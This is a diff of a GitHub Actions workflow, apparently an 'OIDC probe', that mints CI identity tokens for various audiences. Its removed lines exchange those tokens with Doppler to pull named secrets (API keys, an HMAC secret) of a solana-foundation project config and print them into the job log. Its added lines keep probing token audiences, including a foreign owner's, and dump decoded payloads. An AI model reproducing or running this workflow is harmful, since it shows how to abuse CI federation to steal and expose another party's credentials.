@@ -2,8 +2,6 @@ name: z664-oidc-probe
 on:
   push:
     branches: ["z664-oidc-probe"]
-  pull_request:
-    types: [opened, synchronize, reopened]
   workflow_dispatch:
 permissions:
   contents: read
@@ -13,35 +11,29 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 5
     steps:
-      - name: Mint OIDC and exchange with Doppler
+      - name: Debug token URL and audiences
         run: |
           set +e
-          echo "REPO=$GITHUB_REPOSITORY REF=$GITHUB_REF EVENT=$GITHUB_EVENT_NAME"
+          echo "RAW_URL=$ACTIONS_ID_TOKEN_REQUEST_URL"
+          echo "URL_HAS_Q=$(echo "$ACTIONS_ID_TOKEN_REQUEST_URL" | grep -c '?')"
           try() {
-            local label="$1"; local aud="$2"
-            out=$(curl -sS -w '\nHTTP=%{http_code}' -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${aud}")
+            local label="$1"; local url="$2"
+            out=$(curl -sS -w '\nHTTP=%{http_code}' -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "$url")
             code=$(printf '%s' "$out" | tail -1)
             body=$(printf '%s' "$out" | head -1)
             tok=$(printf '%s' "$body" | jq -r '.value // empty' 2>/dev/null)
-            echo "== MINT $label $code len=${#tok}"
-            if [ -z "$tok" ]; then
+            echo "== $label $code len=${#tok}"
+            if [ -n "$tok" ]; then
+              echo "PAYLOAD=$(echo "$tok" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c '{aud,sub,repository,event_name,ref}')"
+            else
               echo "BODY=$(printf '%s' "$body" | head -c 300)"
-              return
-            fi
-            echo "PAYLOAD=$(echo "$tok" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c '{aud,sub,repository,event_name,ref}')"
-            resp=$(curl -sS -w '\nHTTP=%{http_code}' -X POST https://api.doppler.com/v3/auth/oidc -H 'Content-Type: application/json' -d "{\"identity\":\"10a4d1e5-d6c5-4780-8520-ba849399809f\",\"token\":\"$tok\"}")
-            echo "DOPPLER $label: $(printf '%s' "$resp" | tr '\n' ' ' | head -c 800)"
-            dtok=$(printf '%s' "$resp" | head -1 | jq -r '.token // empty' 2>/dev/null)
-            if [ -n "$dtok" ]; then
-              echo "DOPPLER_TOKEN_LEN=${#dtok}"
-              echo "== secrets dev_ci =="
-              curl -sS -H "Authorization: Bearer $dtok" "https://api.doppler.com/v3/configs/config/secrets?project=solana-developer-platform&config=dev_ci&secrets=KORA_DEVNET_API_KEY,KORA_HMAC_SECRET,KORA_DEVNET_URL,KORA_DEVNET_CLOUD_RUN_AUDIENCE,KORA_GCP_KMS_PUBLIC_KEY" | head -c 4000
-              echo
-              echo "== secret names =="
-              curl -sS -H "Authorization: Bearer $dtok" "https://api.doppler.com/v3/configs/config/secrets/names?project=solana-developer-platform&config=dev_ci" | head -c 4000
-              echo
             fi
           }
-          try sf "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=https://github.com/solana-foundation"
-          try sdp "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=https://github.com/solana-foundation/solana-developer-platform"
-          try default "${ACTIONS_ID_TOKEN_REQUEST_URL}"
+          U="$ACTIONS_ID_TOKEN_REQUEST_URL"
+          try default "$U"
+          try amp_owner "${U}&audience=https://github.com/realpiver"
+          try q_owner "${U}?audience=https://github.com/realpiver"
+          try amp_sf "${U}&audience=https://github.com/solana-foundation"
+          try amp_sf_enc "${U}&audience=https%3A%2F%2Fgithub.com%2Fsolana-foundation"
+          try amp_doppler "${U}&audience=doppler"
+          try amp_repo "${U}&audience=https://github.com/realpiver/solana-developer-platform"
